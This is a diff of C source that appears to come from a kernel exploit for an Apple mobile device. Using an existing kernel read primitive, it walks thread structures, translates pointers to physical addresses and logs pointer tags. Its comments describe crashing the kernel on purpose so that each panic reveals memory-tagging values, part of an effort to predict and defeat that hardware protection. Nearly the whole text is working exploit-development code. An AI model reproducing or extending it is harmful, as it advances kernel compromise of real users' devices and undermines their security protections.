@@ -5062,56 +5062,71 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
         fflush(stdout);
         usleep(30000);
     }
-    // Round-5 stored-form probe (#152): present the RAW stored
-    // thread-base pointer (read from task+0x50, base form per #143)
-    // to dereference thread+0x420 (t_tro) and tro+0x28 (owner
-    // task). Boots 12:53/13:45 proved the tag pool cannot be read
-    // with any fixed VA form (expected tag varies per granule:
-    // 0xe boot1 vs 0xf boot3), but the kernel dereferences these
-    // stored pointers daily, so stored tag == granule tag is the
-    // remaining hypothesis. If the reads land and troTask matches
-    // selfTask, first-thread resolution can PRESERVE stored forms
-    // (xpaci+retag replaced) and no tag pool is needed for the
-    // session. A tag mismatch faults in-kernel -- that panic is
-    // itself the refutation.
-    for (int si = 0; si < 2; si++) {
-        struct IrgSample *sp = &samples[si];
-        if (!sp->plain || !sp->raw) continue;
-        uint64_t troRaw = kread64(sp->raw + off_thread_t_tro);
-        uint64_t troTask = troRaw ? kread64(troRaw + off_thread_ro_tro_task) : 0;
-        int match = (troTask && selfTask &&
-                     rc_plain_kernel_ptr(troTask) == rc_plain_kernel_ptr(selfTask)) ? 1 : 0;
-        printf("[td] shP s=%d raw=%llx tro=%llx troTask=%llx selfTask=%llx match=%d\n",
-               si, (unsigned long long)sp->raw,
-               (unsigned long long)troRaw, (unsigned long long)troTask,
-               (unsigned long long)selfTask, match);
-        fflush(stdout);
-        // #155: device 14:07 proved the raw stored deref works
-        // (troRaw returned, canonical form) -- tro+0x28 deref is
-        // funnel-refused. Validate ownership through the thread
-        // element itself instead: scan qwords for plain==selfTask
-        // (candidate thread->task field). All reads present the
-        // raw stored base (uniform element tag); no canonical
-        // deref, no RO seeding. tro PA/pageoff logged to confirm
-        // tro element identity (tro zone elem=64 hdr=0).
-        uint64_t troPA = 0;
-        int troPAok = troRaw ? (rc_pa_for_canon(troRaw, &troPA) ? 1 : 0) : 0;
-        printf("[td] shP2 s=%d troPAok=%d troPA=%llx troPageoff=%llx\n",
-               si, troPAok, (unsigned long long)troPA,
-               (unsigned long long)(troPA & 0x3fffULL));
-        fflush(stdout);
-        int taskHits = 0;
-        for (uint32_t toff = 0; toff + 8 <= krw_thread_zone_elemsize; toff += 8) {
-            uint64_t v = kread64(sp->raw + toff);
-            if (v && selfTask &&
-                rc_plain_kernel_ptr(v) == rc_plain_kernel_ptr(selfTask)) {
-                printf("[td] shP3 s=%d taskFieldOff=%x val=%llx\n",
-                       si, toff, (unsigned long long)v);
-                fflush(stdout);
-                if (++taskHits >= 4) break;
+    // #156 stored-tag walk probe (replaces #152/#154 si loop):
+    // boot 14:07 (#152) PANICKED at si=1: tail stored tag 0xe but
+    // granule tag 0xd (panic x1 == raw+0x420 exactly). Head
+    // stored==granule (tag 9, read OK, idx0). Hypothesis: stored
+    // tag = IRG(elemVA, 0xd555) always, granule = IRG(elemVA, seed
+    // by (epp-idx) parity) -- even parity matched, odd mismatched.
+    // Walk the task thread list in stored form (one t_tro read per
+    // element; owner scan on matches) logging (elemVA, idx,
+    // parity, storedTag). First mismatch panics; the panic string
+    // supplies that granule tag. One boot yields several
+    // (stored, granule, idx) points for software-IRG fitting.
+    {
+        uint64_t headRawW = samples[0].raw;
+        uint64_t curW = headRawW;
+        for (int wi = 0; wi < 16 && curW; wi++) {
+            uint64_t cCanon = rc_canonical_from_raw44(curW);
+            uint64_t cPA = 0;
+            int paOk = (cCanon && rc_pa_for_canon(cCanon, &cPA)) ? 1 : 0;
+            uint32_t idxW = 0xffffffffULL;
+            if (paOk && krw_thread_zone_elemsize &&
+                ((cPA & 0x3fffULL) >= krw_thread_zone_hdr) &&
+                (((cPA & 0x3fffULL) - krw_thread_zone_hdr) % krw_thread_zone_elemsize) == 0)
+                idxW = (uint32_t)(((cPA & 0x3fffULL) - krw_thread_zone_hdr) / krw_thread_zone_elemsize);
+            int parityW = (idxW != 0xffffffffULL) ? (int)((krw_thread_zone_epp - idxW) & 1ULL) : -1;
+            uint64_t troV = kread64(curW + off_thread_t_tro);
+            printf("[td] shW i=%d raw=%llx storedTag=%x idx=%u parity=%d tro=%llx\n",
+                   wi, (unsigned long long)curW,
+                   (unsigned int)((curW >> 56) & 0xfULL), idxW, parityW,
+                   (unsigned long long)troV);
+            fflush(stdout);
+            int taskHits = 0;
+            for (uint32_t toff = 0; toff + 8 <= krw_thread_zone_elemsize; toff += 8) {
+                uint64_t v = kread64(curW + toff);
+                if (v && selfTask &&
+                    rc_plain_kernel_ptr(v) == rc_plain_kernel_ptr(selfTask)) {
+                    printf("[td] shW3 i=%d taskFieldOff=%x val=%llx\n",
+                           wi, toff, (unsigned long long)v);
+                    fflush(stdout);
+                    if (++taskHits >= 4) break;
+                }
             }
+            uint64_t nxtW = kread64(curW + off_thread_task_threads_next);
+            if (!nxtW || nxtW == headRawW) break;
+            uint64_t pickW = nxtW;
+            {
+                uint64_t nCanon = rc_canonical_from_raw44(nxtW);
+                uint64_t nPA = 0;
+                int nOk = (nCanon && rc_pa_for_canon(nCanon, &nPA) &&
+                           ((nPA & 0x3fffULL) >= krw_thread_zone_hdr) &&
+                           krw_thread_zone_elemsize &&
+                           (((nPA & 0x3fffULL) - krw_thread_zone_hdr) % krw_thread_zone_elemsize) == 0);
+                if (!nOk && off_thread_task_threads_next && nxtW > off_thread_task_threads_next) {
+                    uint64_t altW = nxtW - off_thread_task_threads_next;
+                    uint64_t aCanon = rc_canonical_from_raw44(altW);
+                    uint64_t aPA = 0;
+                    if (aCanon && rc_pa_for_canon(aCanon, &aPA) &&
+                        ((aPA & 0x3fffULL) >= krw_thread_zone_hdr) &&
+                        krw_thread_zone_elemsize &&
+                        (((aPA & 0x3fffULL) - krw_thread_zone_hdr) % krw_thread_zone_elemsize) == 0)
+                        pickW = altW;
+                }
+            }
+            curW = pickW;
+            usleep(30000);
         }
-        usleep(30000);
     }
     int matchCnt[2][3] = {{0}};
     for (int form = 0; form < 2; form++)
